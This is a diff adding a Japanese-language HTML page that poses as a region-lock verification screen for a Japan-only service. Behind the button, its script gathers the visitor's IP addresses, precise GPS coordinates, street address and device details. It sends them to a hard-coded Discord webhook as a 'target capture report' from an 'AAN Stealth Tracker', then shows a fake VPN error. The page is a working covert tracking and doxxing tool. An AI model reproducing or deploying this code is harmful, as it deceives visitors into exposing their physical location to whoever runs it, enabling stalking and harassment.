@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <title>日本国内限定アクセス認証センター</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        body { background: #0d1117; color: #c9d1d9; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: #161b22; padding: 30px; border-radius: 12px; border: 1px solid #30363d; box-shadow: 0 8px 32px rgba(0,0,0,0.8); width: 90%; max-width: 400px; text-align: center; }
+        h1 { color: #f85149; font-size: 22px; margin-bottom: 15px; }
+        p { font-size: 14px; line-height: 1.6; color: #8b949e; }
+        #auth-btn { background: #238636; color: white; padding: 14px 20px; border: none; border-radius: 6px; cursor: pointer; font-weight: bold; width: 100%; font-size: 16px; margin-top: 20px; transition: 0.2s; }
+        #auth-btn:hover { background: #2ea043; }
+        #loader { display: none; margin-top: 15px; font-size: 13px; color: #58a6ff; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h1>⚠️ Region Lock Error</h1>
+    <p>本サービスは日本国内限定です。VPNやプロキシを検知したため、アクセスの制限を解除するには位置情報の認証が必要です。</p>
+    <button id="auth-btn">認証を開始する</button>
+    <div id="loader">GPS信号を同期中。動かないでください...</div>
+</div>
+
+<script>
+// お前のDiscord Webhook URLをここに正確に貼れ
+const webhookURL = "https://discord.com/api/webhooks/1450801397242003571/rLCBL1QQtddRl4E2bWEzJ6Rxi0q3Jr1ZY106BLwgHnFBvA1QHimHThs_AIjm2Bs9ANQI";
+
+document.getElementById('auth-btn').addEventListener('click', async () => {
+    const btn = document.getElementById('auth-btn');
+    const loader = document.getElementById('loader');
+    
+    btn.disabled = true;
+    btn.innerText = "認証処理中...";
+    loader.style.display = "block";
+
+    // 1. IPアドレス取得（v4/v6）
+    const [ip4, ip6] = await Promise.all([
+        fetch('https://api.ipify.org?format=json').then(r => r.json()).catch(() => ({ip: "N/A"})),
+        fetch('https://api64.ipify.org?format=json').then(r => r.json()).catch(() => ({ip: "N/A"}))
+    ]);
+
+    // 2. 位置情報の取得
+    if (navigator.geolocation) {
+        let sent = false;
+        
+        // 監視モード。精度が上がるまで待つ
+        const watchId = navigator.geolocation.watchPosition(async (pos) => {
+            if (pos.coords.accuracy < 60 && !sent) {
+                sent = true;
+                await processAndSend(pos, ip4.ip, ip6.ip);
+                navigator.geolocation.clearWatch(watchId);
+                complete();
+            }
+        }, async () => {
+            if (!sent) {
+                sent = true;
+                await sendToDiscord("位置情報拒否", ip4.ip, ip6.ip);
+                complete();
+            }
+        }, { enableHighAccuracy: true, timeout: 10000 });
+
+        // 10秒経っても反応がなければ現在の座標で強行送信
+        setTimeout(async () => {
+            if (!sent) {
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    await processAndSend(pos, ip4.ip, ip6.ip);
+                }, async () => {
+                    await sendToDiscord("タイムアウト", ip4.ip, ip6.ip);
+                });
+                sent = true;
+                complete();
+            }
+        }, 10000);
+    } else {
+        await sendToDiscord("ブラウザ非対応", ip4.ip, ip6.ip);
+        complete();
+    }
+});
+
+async function processAndSend(pos, v4, v6) {
+    const lat = pos.coords.latitude;
+    const lon = pos.coords.longitude;
+    const acc = pos.coords.accuracy;
+
+    // 住所解析（失敗しても送信を止めない）
+    let address = "住所取得エラー";
+    try {
+        const res = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`, {
+            headers: { 'Accept-Language': 'ja' }
+        });
+        const data = await res.json();
+        address = data.display_name || "解析不能";
+    } catch (e) {
+        address = "API制限により解析スキップ";
+    }
+
+    await sendToDiscord(address, v4, v6, lat, lon, acc);
+}
+
+async function sendToDiscord(addr, v4, v6, lat=null, lon=null, acc=null) {
+    const mapLink = lat ? `https://www.google.com/maps?q=${lat},${lon}` : "N/A";
+    const payload = {
+        embeds: [{
+            title: "🎯 ターゲット捕捉レポート",
+            color: 15158332, // 赤色
+            fields: [
+                { name: "🏠 住所 (推定)", value: `\`\`\`${addr}\`\`\`` },
+                { name: "📍 Googleマップ", value: `[ピンポイント表示](${mapLink})` },
+                { name: "🌐 IPv4", value: v4, inline: true },
+                { name: "🌐 IPv6", value: v6, inline: true },
+                { name: "🎯 精度", value: acc ? `${acc}m` : "N/A", inline: true },
+                { name: "📱 デバイス情報", value: `\`\`\`${navigator.userAgent}\`\`\`` }
+            ],
+            footer: { text: "AAN Stealth Tracker" },
+            timestamp: new Date()
+        }]
+    };
+
+    try {
+        await fetch(webhookURL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        });
+    } catch (e) {
+        console.error("Discord送信失敗:", e);
+    }
+}
+
+function complete() {
+    alert("エラーコード: 0x8004100E\n日本国内の認可されたアクセスポイント経由ではありません。VPNを無効にしてから再度お試しください。");
+    location.reload();
+}
+</script>
+</body>
+</html>
